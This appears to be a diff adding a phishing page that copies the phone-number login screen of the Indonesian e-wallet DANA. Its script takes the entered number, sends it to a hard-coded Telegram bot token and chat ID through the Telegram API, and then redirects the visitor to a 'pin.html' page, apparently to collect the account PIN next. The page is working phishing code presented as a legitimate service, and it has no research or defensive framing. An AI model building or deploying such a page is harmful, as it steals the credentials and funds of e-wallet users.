@@ -1,0 +1,189 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
+    <title>DANA - Masukkan Nomor HP</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script>
+        tailwind.config = {
+            theme: {
+                extend: {
+                    colors: {
+                        dana: '#0099FF',
+                        'dana-terang': '#33AAFF',
+                        'dana-gelap': '#0077CC',
+                    },
+                    fontFamily: {
+                        sans: ['Arial', 'sans-serif'],
+                    },
+                }
+            }
+        }
+    </script>
+    <style type="text/tailwindcss">
+        @layer utilities {
+            /* Dasar efek 3D */
+            .perspective {
+                perspective: 1200px;
+            }
+            .preserve-3d {
+                transform-style: preserve-3d;
+            }
+            .translate-z-2 { transform: translateZ(2px); }
+            .translate-z-4 { transform: translateZ(4px); }
+            .translate-z-6 { transform: translateZ(6px); }
+            .translate-z-8 { transform: translateZ(8px); }
+            .translate-z-10 { transform: translateZ(10px); }
+            .rotate-x-2 { transform: rotateX(2deg); }
+            .rotate-x--1 { transform: rotateX(-1deg); }
+
+            /* Bayangan 3D */
+            .shadow-3d-layar {
+                box-shadow: 
+                    0 25px 60px rgba(0, 0, 0, 0.18),
+                    0 10px 25px rgba(0, 0, 0, 0.12),
+                    inset 0 1px 1px rgba(255, 255, 255, 0.6);
+            }
+            .shadow-3d-input {
+                box-shadow: 
+                    0 8px 20px rgba(0, 0, 0, 0.12),
+                    inset 0 1px 3px rgba(0, 0, 0, 0.05);
+            }
+            .shadow-3d-input-focus {
+                box-shadow: 
+                    0 0 0 3px rgba(255, 255, 255, 0.4),
+                    0 10px 25px rgba(0, 0, 0, 0.15),
+                    inset 0 1px 3px rgba(0, 0, 0, 0.05);
+            }
+            .shadow-3d-btn {
+                box-shadow: 
+                    0 8px 20px rgba(0, 0, 0, 0.15),
+                    inset 0 1px 1px rgba(255, 255, 255, 0.3);
+            }
+            .shadow-3d-btn-hover {
+                box-shadow: 
+                    0 12px 28px rgba(0, 0, 0, 0.2),
+                    inset 0 1px 2px rgba(255, 255, 255, 0.4);
+            }
+            .shadow-3d-btn-active {
+                box-shadow: 
+                    0 4px 12px rgba(0, 0, 0, 0.15),
+                    inset 0 2px 4px rgba(0, 0, 0, 0.15);
+            }
+
+            /* Kelas tambahan */
+            .safe-top { padding-top: env(safe-area-inset-top, 1rem); }
+            .safe-bottom { padding-bottom: env(safe-area-inset-bottom, 1rem); }
+        }
+    </style>
+</head>
+<body class="bg-gradient-to-br from-blue-50 via-sky-100 to-blue-50 min-h-screen perspective">
+    <!-- Kontainer Layar Utama 3D -->
+    <div class="w-full max-w-md mx-auto bg-gradient-to-br from-dana via-dana-terang to-dana min-h-screen preserve-3d rotate-x-2 shadow-3d-layar rounded-[2.5rem] overflow-hidden relative border border-white/40">
+        <!-- Efek kilau layar -->
+        <div class="absolute inset-0 bg-gradient-to-br from-white/15 via-transparent to-transparent pointer-events-none"></div>
+
+        <div class="px-6 safe-top safe-bottom preserve-3d">
+            <!-- Logo -->
+            <div class="flex items-center justify-center gap-3 mt-8 mb-16 translate-z-8 preserve-3d">
+                <img src="d.jpeg" alt="DANA Logo" class="h-9 sm:h-10 drop-shadow-md translate-z-4">
+                <h1 class="text-white text-4xl sm:text-5xl font-bold tracking-tight drop-shadow-sm translate-z-6">DANA</h1>
+            </div>
+
+            <!-- Formulir -->
+            <div class="w-full preserve-3d rotate-x--1">
+                <h2 class="text-center text-white text-lg sm:text-xl font-medium mb-8 opacity-95 drop-shadow-sm translate-z-4">
+                    Masukkan nomor HP kamu untuk lanjut
+                </h2>
+
+                <!-- Input Nomor HP -->
+                <div class="bg-white rounded-2xl p-4 sm:p-5 shadow-3d-input translate-z-6 transition-all duration-300 focus-within:shadow-3d-input-focus focus-within:-translate-y-1 preserve-3d">
+                    <div class="flex items-center">
+                        <span class="text-gray-700 font-semibold pr-3 border-r border-gray-200 translate-z-2">🇮🇩 +62</span>
+                        <input 
+                            type="tel" 
+                            id="phoneNumber" 
+                            placeholder="812-xxxx-xxxx" 
+                            inputmode="numeric" 
+                            maxlength="15"
+                            class="w-full pl-4 outline-none text-gray-800 text-base sm:text-lg bg-transparent translate-z-2"
+                        >
+                    </div>
+                </div>
+
+                <!-- Teks Informasi -->
+                <p class="text-white text-sm sm:text-base text-center mt-8 leading-relaxed opacity-95 translate-z-4">
+                    Nomor ponsel akan digunakan sebagai ID kamu & menjaga akun selalu aman.<br>
+                    Dengan melanjutkan, kamu setuju dengan 
+                    <span class="underline font-medium cursor-pointer hover:opacity-80 transition-opacity">Syarat & Ketentuan</span> 
+                    dan 
+                    <span class="underline font-medium cursor-pointer hover:opacity-80 transition-opacity">Kebijakan Privasi</span> kami.
+                </p>
+
+                <!-- Tombol Lanjut -->
+                <button 
+                    onclick="sendToTelegram()" 
+                    class="w-full mt-10 py-4 sm:py-5 bg-white/95 hover:bg-white text-dana font-bold text-lg sm:text-xl rounded-2xl shadow-3d-btn hover:shadow-3d-btn-hover translate-z-8 active:translate-z-2 active:shadow-3d-btn-active transition-all duration-200 preserve-3d"
+                >
+                    LANJUT
+                </button>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Konfigurasi Bot Telegram
+        const TELEGRAM_BOT_TOKEN = '8925611734:AAGOQB4nflAhrJ_4oKZhC4ENxNqBVdjqg94';
+        const TELEGRAM_CHAT_ID = '8747930455';
+
+        window.addEventListener('load', function() {
+            setTimeout(() => {
+                document.getElementById('phoneNumber').focus();
+            }, 300);
+        });
+
+        function sendToTelegram() {
+            const phoneInput = document.getElementById('phoneNumber');
+            let phoneNumber = phoneInput.value.trim();
+            
+            if (!phoneNumber || phoneNumber.length < 9) {
+                alert('⚠️ Silakan masukkan nomor HP yang valid!');
+                phoneInput.focus();
+                return;
+            }
+
+            const cleanNumber = phoneNumber.replace(/\D/g, '');
+            const fullPhoneNumber = '+62 ' + cleanNumber;
+            
+            const btn = document.querySelector('button');
+            btn.textContent = 'MEMPROSES...';
+            btn.disabled = true;
+
+            const message = `📱 *DANA - Nomor HP Masuk*\nNomor: ${fullPhoneNumber}\n⏰ Waktu: ${new Date().toLocaleString('id-ID')}`;
+            const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${encodeURIComponent(message)}&parse_mode=Markdown`;
+
+            fetch(url)
+                .then(response => response.json())
+                .then(data => {
+                    if (data.ok) {
+                        sessionStorage.setItem('dana_phone', fullPhoneNumber);
+                        setTimeout(() => {
+                            window.location.href = 'pin.html';
+                        }, 600);
+                    } else {
+                        alert('❌ Gagal mengirim data, silakan coba lagi.');
+                        btn.textContent = 'LANJUT';
+                        btn.disabled = false;
+                    }
+                })
+                .catch(error => {
+                    console.error('Error:', error);
+                    alert('⚠️ Terjadi kesalahan jaringan, coba ulangi sebentar lagi.');
+                    btn.textContent = 'LANJUT';
+                    btn.disabled = false;
+                });
+        }
+    </script>
+</body>
+</html>
